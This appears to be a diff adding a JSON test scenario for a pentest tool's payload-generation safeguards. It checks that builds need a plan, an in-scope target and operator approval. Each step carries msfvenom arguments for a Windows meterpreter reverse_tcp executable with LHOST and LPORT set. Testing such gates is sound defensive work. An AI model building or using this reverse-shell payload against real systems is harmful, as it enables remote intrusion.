@@ -1,0 +1,146 @@
+{
+  "name": "payload-artifact",
+  "description": "C4's gate chain, the strictest in the product. Building without a plan is refused; a plan for a different asset does not authorise this one; an out-of-scope asset is refused before an operator is ever asked; a denied per-artifact approval stops the build. Exactly one payload is produced, and only after it was planned, authorized and approved.",
+  "engagement": {
+    "name": "Q1 internal — payloads",
+    "target": "10.0.0.5",
+    "scope": {
+      "cidrs": [
+        "10.0.0.0/24"
+      ]
+    },
+    "authorization": {
+      "valid_from_offset": "-24h",
+      "valid_until_offset": "72h",
+      "attested": true
+    }
+  },
+  "tools": [
+    {
+      "name": "msfvenom",
+      "params": [
+        {
+          "name": "additional_args",
+          "format": "positional",
+          "position": 0
+        }
+      ]
+    }
+  ],
+  "steps": [
+    {
+      "kind": "builtin",
+      "tool": "generate_payload",
+      "args": {
+        "payload": "windows/x64/meterpreter/reverse_tcp",
+        "format": "exe",
+        "target": "10.0.0.5",
+        "options": {
+          "LHOST": "10.0.0.1",
+          "LPORT": 4444
+        },
+        "rationale": "Building without planning first — must be refused."
+      },
+      "expect": {
+        "rejected": true,
+        "output_contains": [
+          "REFUSED",
+          "nothing is built that was not planned first"
+        ]
+      }
+    },
+    {
+      "kind": "builtin",
+      "tool": "generate_payload",
+      "args": {
+        "payload": "windows/x64/meterpreter/reverse_tcp",
+        "format": "exe",
+        "target": "192.168.99.9",
+        "dry_run": true,
+        "rationale": "An asset outside the agreed range."
+      },
+      "expect": {
+        "rejected": true,
+        "output_contains": [
+          "REFUSED",
+          "rules of engagement"
+        ]
+      }
+    },
+    {
+      "kind": "builtin",
+      "tool": "generate_payload",
+      "args": {
+        "payload": "windows/x64/meterpreter/reverse_tcp",
+        "format": "exe",
+        "target": "10.0.0.5",
+        "options": {
+          "LHOST": "10.0.0.1",
+          "LPORT": 4444
+        },
+        "dry_run": true,
+        "rationale": "Plan the payload for the compromised host."
+      },
+      "expect": {
+        "output_contains": [
+          "PLANNED",
+          "nothing was built",
+          "plan_attempt_id"
+        ]
+      }
+    },
+    {
+      "kind": "builtin",
+      "tool": "generate_payload",
+      "dispatches_tool": "msfvenom",
+      "args": {
+        "payload": "windows/x64/meterpreter/reverse_tcp",
+        "format": "exe",
+        "target": "10.0.0.5",
+        "options": {
+          "LHOST": "10.0.0.1",
+          "LPORT": 4444
+        },
+        "plan_attempt_id": 1,
+        "rationale": "Operator will decline this one."
+      },
+      "stub": {
+        "output": "MUST NEVER RUN"
+      },
+      "expect": {
+        "approval": "deny",
+        "output_contains": [
+          "REFUSED",
+          "denied approval"
+        ]
+      }
+    },
+    {
+      "kind": "builtin",
+      "tool": "generate_payload",
+      "dispatches_tool": "msfvenom",
+      "args": {
+        "payload": "windows/x64/meterpreter/reverse_tcp",
+        "format": "exe",
+        "target": "10.0.0.5",
+        "options": {
+          "LHOST": "10.0.0.1",
+          "LPORT": 4444
+        },
+        "plan_attempt_id": 1,
+        "rationale": "Approved after review: proving code execution on the compromised host."
+      },
+      "stub": {
+        "output": "PAYLOAD-BYTES-PLACEHOLDER-0123456789"
+      },
+      "expect": {
+        "approval": "approve",
+        "output_contains": [
+          "generated",
+          "sha256",
+          "did NOT deliver"
+        ]
+      }
+    }
+  ]
+}
